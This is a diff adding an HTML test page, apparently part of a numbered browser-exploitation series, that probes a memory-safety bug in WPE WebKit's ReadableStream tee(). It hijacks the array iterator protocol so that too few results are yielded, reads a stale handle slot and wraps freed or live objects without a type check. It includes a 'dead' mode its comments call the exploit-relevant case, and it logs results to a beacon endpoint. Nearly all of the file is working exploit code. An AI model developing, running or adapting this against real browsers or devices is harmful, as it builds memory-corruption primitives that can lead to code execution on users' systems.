@@ -1,0 +1,268 @@
+<!DOCTYPE html>
+<html><head><meta charset="utf-8">
+<meta http-equiv="Cache-Control" content="no-cache,no-store,must-revalidate">
+<title>V702 streams tee under-yield stale slot</title></head>
+<body><pre id="out">V702 - tee() under-yield: the 2nd slot of the 128B results Vector is never constructed, so a recycled chunk can hand us a stale JSObject.</pre>
+<script>
+/* V702  (streams pivot after CSSFontFace closed as leak-only)
+ *
+ * Source facts (wpewebkit-2.42.5):
+ *  - InternalReadableStream::tee() (181-196) consumes the JS array returned by
+ *    the builtin through Detail::SequenceConverter<IDLObject>::convert, then
+ *    does results[1] after only an ASSERT(results.size() == 2). ASSERTs are
+ *    compiled out in release.
+ *  - GenericSequenceConverter starts from an EMPTY Vector and appends one
+ *    element per yielded value (JSDOMConvertSequences.h:47-60). WTF's first
+ *    growth is 16 elements, so the buffer is 16 * 8 = 128 bytes.
+ *  - The iterator path is used because replacing Array.prototype[Symbol.iterator]
+ *    makes isIteratorProtocolFastAndNonObservable() false, so the fast indexed
+ *    JSArray path is skipped (V695 confirmed this on device).
+ *  - SequenceStorageType for IDLObject is JSC::Strong<JSObject>, i.e. an 8-byte
+ *    handle slot. JSC's HandleSet dequeues freed slots LIFO and does NOT clear
+ *    the value, so a stale slot still dereferences to the object that owned it.
+ *
+ * Therefore: seed the chunk with two live streams, free it, then under-yield by
+ * one. results[0] takes back the most recently freed handle slot, and results[1]
+ * reads the other freed slot, which still resolves to one of the seeded
+ * streams. InternalReadableStream::fromObject then wraps it with no type check.
+ *
+ * DISCRIMINATOR: every wrapper forwards to the stream builtins through
+ * guardedObject() (isLocked:93, cancel:205). So if z[1] truly wraps our seeded
+ * stream, z[1].cancel() runs its underlying-source cancel callback and flips
+ * its locked flag. A plain object cannot fake that.
+ *
+ * op=ctl      : plain tee(), sanity - two distinct live ReadableStreams
+ * op=seedctl  : seed rA/rB, then a NORMAL 2-element tee and cancel z[1].
+ *               rA/rB must stay untouched (proves the discriminator is specific)
+ * op=seed     : seed rA/rB, then under-yield by one -> expect STALE-ALIAS-A or
+ *               STALE-ALIAS-B. Alive objects only, should NOT crash.
+ * op=dead     : same seed, then drop rA/rB and force GC, then under-yield.
+ *               z[1] wraps a dead cell - the exploit-relevant case. MAY CRASH.
+ * op=repeat   : 20 independent seed+under-yield rounds with fresh streams,
+ *               counts how reliable the stale-slot read is.
+ * op=reset    : clear v694..v702 once-guards
+ *
+ * Note: under-yield to ZERO elements is deliberate NOT tested - the Vector
+ * buffer is never allocated, so results[1] is a guaranteed null dereference
+ * with no information.
+ *
+ * One shot per WebProcess per op.
+ */
+'use strict';
+var PARAM = {};
+try {
+  var parts = location.search.replace(/^\?/, '').split('&');
+  for (var qi = 0; qi < parts.length; qi++) {
+    if (!parts[qi]) continue;
+    var kv = parts[qi].split('=');
+    PARAM[kv[0]] = decodeURIComponent(kv[1] || '');
+  }
+} catch (e) {}
+
+var MODE = PARAM.op || 'ctl';
+var O = document.getElementById('out');
+function say(s) { O.textContent += '\n' + s; }
+
+function st() {
+  try { if (window.localStorage) return window.localStorage; } catch (e) {}
+  try { if (window.sessionStorage) return window.sessionStorage; } catch (e) {}
+  return null;
+}
+var ST = st();
+function stGet(k) { try { return ST ? ST.getItem(k) : null; } catch (e) { return null; } }
+function stSet(k, v) { try { if (ST) ST.setItem(k, v); } catch (e) {} }
+
+function bks(tag, body) {
+  var u = '/beacon/V702-' + tag + '?d=' + encodeURIComponent(String(body == null ? '' : body).slice(0, 900)) + '&t=' + Date.now() + '&s=1';
+  try { var x = new XMLHttpRequest(); x.open('GET', u, false); x.send(null); } catch (e) {}
+}
+function clearOnce() {
+  var n = 0, pref = ['v694c_', 'v695c_', 'v696c_', 'v697c_', 'v698c_', 'v699c_', 'v700c_', 'v701c_', 'v702c_'];
+  try {
+    var keys = [];
+    for (var k = 0; k < ST.length; k++) keys.push(ST.key(k));
+    for (var j = 0; j < keys.length; j++) {
+      for (var p = 0; p < pref.length; p++) {
+        if (keys[j] && keys[j].indexOf(pref[p]) === 0) { ST.removeItem(keys[j]); n++; break; }
+      }
+    }
+  } catch (e) {}
+  return n;
+}
+
+if (MODE === 'reset' || PARAM.reset === '1') {
+  bks('ORESET', 'cleared=' + clearOnce());
+  say('all guards cleared. Reload the index.');
+  bks('OSTEP', 'op=reset,done=1');
+} else {
+  var onceKey = 'v702c_' + MODE;
+  var once = PARAM.once === '1';
+  var blocked = false;
+  if (once) {
+    if (stGet(onceKey) === '1') blocked = true;
+    else stSet(onceKey, '1');
+  }
+
+  if (blocked) {
+    bks('OBLOCK', 'op=' + MODE);
+    say('BLOCKED (tap RESET)');
+  } else {
+    bks('OBOOT', 'op=' + MODE + ',once=' + (once ? 1 : 0));
+
+    var savedIter = Array.prototype[Symbol.iterator];
+    function restore() { try { Array.prototype[Symbol.iterator] = savedIter; } catch (e) {} }
+
+    function mkStream(tag) {
+      var state = { tag: tag, cancels: 0, pulls: 0 };
+      var rs = new ReadableStream({
+        start: function () {},
+        pull: function () { state.pulls++; },
+        cancel: function () { state.cancels++; }
+      }, { highWaterMark: 0 });
+      return { rs: rs, st: state };
+    }
+
+    /* yields exactly k items, cycling through objs */
+    function poison(k, objs) {
+      return function () {
+        var i = 0;
+        var it = { next: function () { if (i >= k) return { done: true }; var v = objs[i % objs.length]; i++; return { value: v, done: false }; } };
+        it[Symbol.iterator] = function () { return this; };
+        return it;
+      };
+    }
+
+    function churn() {
+      for (var r = 0; r < 10; r++) {
+        var junk = new Uint8Array(2 * 1024 * 1024);
+        junk[0] = r & 255; junk[junk.length - 1] = 1;
+        var arr = new Array(20000);
+        for (var a = 0; a < arr.length; a += 997) arr[a] = { x: a };
+        junk = null; arr = null;
+      }
+    }
+
+    function freshStream() {
+      return new ReadableStream({ start: function (c) { c.close(); } });
+    }
+    function safeTee() { return freshStream().tee(); }
+
+    function lockedOf(x) { try { return String(x.locked); } catch (e) { return 'throw:' + (e && e.name); } }
+    function cancelOf(x) { try { x.cancel('MARK'); return 'ok'; } catch (e) { return 'throw:' + (e && e.name); } }
+
+    /* Seed the 128B results Vector with two live streams, then run one tee.
+       k = 2 normal control, k = 1 under-yield. Returns a result record. */
+    function seedThenTee(k, filler) {
+      var A = mkStream('rA'), B = mkStream('rB');
+      var z = null, err = 'none';
+      try {
+        Array.prototype[Symbol.iterator] = poison(2, [A.rs, B.rs]);
+        safeTee();
+        if (k === 2) { z = safeTee(); }
+        else {
+          Array.prototype[Symbol.iterator] = poison(1, [filler]);
+          z = safeTee();
+        }
+      } catch (e) { err = String(e && e.name) + ':' + String(e && e.message).slice(0, 70); }
+      restore();
+      return { A: A, B: B, z: z, err: err };
+    }
+
+    function runCtl() {
+      var pair = null, err = 'none';
+      try { pair = safeTee(); } catch (e) { err = String(e && e.name) + ':' + String(e && e.message).slice(0, 60); }
+      if (!pair) { bks('CTL-ERR', err); bks('OSTEP', 'op=' + MODE + ',done=1'); return; }
+      var same = false;
+      try { same = (pair[0] === pair[1]); } catch (e) {}
+      bks('CTL', 'len=' + pair.length + ',st0=' + (pair[0] instanceof ReadableStream) + ',st1=' + (pair[1] instanceof ReadableStream) + ',same=' + same + ',l0=' + lockedOf(pair[0]) + ',l1=' + lockedOf(pair[1]));
+      say('ctl len=' + pair.length);
+      bks('OSTEP', 'op=' + MODE + ',done=1');
+    }
+
+    function runSeed(kind) {
+      if (kind === 'dead') {
+        var A0 = mkStream('rA'), B0 = mkStream('rB');
+        var seeded = false;
+        try {
+          Array.prototype[Symbol.iterator] = poison(2, [A0.rs, B0.rs]);
+          safeTee();
+          seeded = true;
+        } catch (e) { restore(); bks('SEED-ERR', String(e && e.name)); bks('OSTEP', 'op=' + MODE + ',done=1'); return; }
+        restore();
+        A0 = null; B0 = null;
+        bks('SEEDED', 'seeded=' + seeded);
+        churn();
+        bks('COLLECTED', 'dropped seed refs and churned GC');
+        var z = null, err = 'none';
+        try {
+          Array.prototype[Symbol.iterator] = poison(1, [{ fake: 1 }]);
+          z = safeTee();
+        } catch (e) { err = String(e && e.name) + ':' + String(e && e.message).slice(0, 70); }
+        restore();
+        if (!z) { bks('TEE-ERR', 'err=' + err); bks('OSTEP', 'op=' + MODE + ',done=1'); return; }
+        bks('TEE', 'kind=dead,len=' + z.length + ',inst1=' + (z[1] instanceof ReadableStream));
+        bks('LOCK', 'l1=' + lockedOf(z[1]));
+        var c1 = cancelOf(z[1]);
+        bks('CANCEL', 'c1=' + c1);
+        bks('OSTEP', 'op=' + MODE + ',done=1');
+        return;
+      }
+
+      var r = seedThenTee(kind === 'seedctl' ? 2 : 1, { fake: 1 });
+      bks('SETUP', 'kind=' + kind + ',cA=' + r.A.st.cancels + ',cB=' + r.B.st.cancels + ',lA=' + r.A.rs.locked + ',lB=' + r.B.rs.locked);
+      if (!r.z) { bks('TEE-ERR', 'err=' + r.err); bks('OSTEP', 'op=' + MODE + ',done=1'); return; }
+      var z = r.z;
+      bks('TEE', 'kind=' + kind + ',len=' + z.length + ',inst0=' + (z[0] instanceof ReadableStream) + ',inst1=' + (z[1] instanceof ReadableStream));
+      say('tee kind=' + kind + ' len=' + z.length);
+
+      var l0 = lockedOf(z[0]), l1 = lockedOf(z[1]);
+      bks('LOCK', 'l0=' + l0 + ',l1=' + l1);
+      var c1 = cancelOf(z[1]);
+      var dA = r.A.st.cancels, dB = r.B.st.cancels;
+      var verdict;
+      if (dA > 0 && dB > 0) verdict = 'ALIAS-BOTH';
+      else if (dA > 0) verdict = 'STALE-ALIAS-A';
+      else if (dB > 0) verdict = 'STALE-ALIAS-B';
+      else verdict = 'NO-ALIAS';
+      if (kind === 'seedctl' && (dA > 0 || dB > 0)) verdict = 'DISCRIMINATOR-BROKEN';
+      bks('VERDICT', verdict + ',dA=' + dA + ',dB=' + dB + ',lA=' + r.A.rs.locked + ',lB=' + r.B.rs.locked + ',c1=' + c1 + ',l0=' + l0 + ',l1=' + l1);
+      say('verdict=' + verdict + ' dA=' + dA + ' dB=' + dB);
+      bks('OSTEP', 'op=' + MODE + ',done=1');
+    }
+
+    function runRepeat() {
+      var N = 20, aliasA = 0, aliasB = 0, none = 0, threw = 0, bad = 0;
+      for (var i = 0; i < N; i++) {
+        var r = seedThenTee(1, { fake: i });
+        if (!r.z) { threw++; continue; }
+        var c1 = cancelOf(r.z[1]);
+        var dA = r.A.st.cancels, dB = r.B.st.cancels;
+        if (dA > 0 && dB > 0) bad++;
+        else if (dA > 0) aliasA++;
+        else if (dB > 0) aliasB++;
+        else none++;
+        if (dA || dB) bks('ROUND', 'i=' + i + ',dA=' + dA + ',dB=' + dB + ',l1=' + String(r.z[1].locked) + ',c1=' + c1);
+      }
+      bks('REPEAT', 'n=' + N + ',aliasA=' + aliasA + ',aliasB=' + aliasB + ',none=' + none + ',threw=' + threw + ',bad=' + bad);
+      say('repeat aA=' + aliasA + ' aB=' + aliasB + ' none=' + none + ' threw=' + threw);
+      bks('OSTEP', 'op=' + MODE + ',done=1');
+    }
+
+    function run() {
+      try {
+        say('ua=' + navigator.userAgent);
+        say('mode=' + MODE);
+        if (MODE === 'ctl') runCtl();
+        else if (MODE === 'seedctl') runSeed('seedctl');
+        else if (MODE === 'seed') runSeed('seed');
+        else if (MODE === 'dead') runSeed('dead');
+        else if (MODE === 'repeat') runRepeat();
+        else { bks('BADMODE', MODE); bks('OSTEP', 'op=' + MODE + ',done=1'); }
+      } catch (e) { restore(); bks('FATAL', String(e && e.name) + ':' + String(e && e.message).slice(0, 80)); bks('OSTEP', 'op=' + MODE + ',done=1'); }
+    }
+    if (document.readyState === 'complete' || document.readyState === 'interactive') setTimeout(run, 0);
+    else document.addEventListener('DOMContentLoaded', run);
+  }
+}
+</script>
+</body></html>
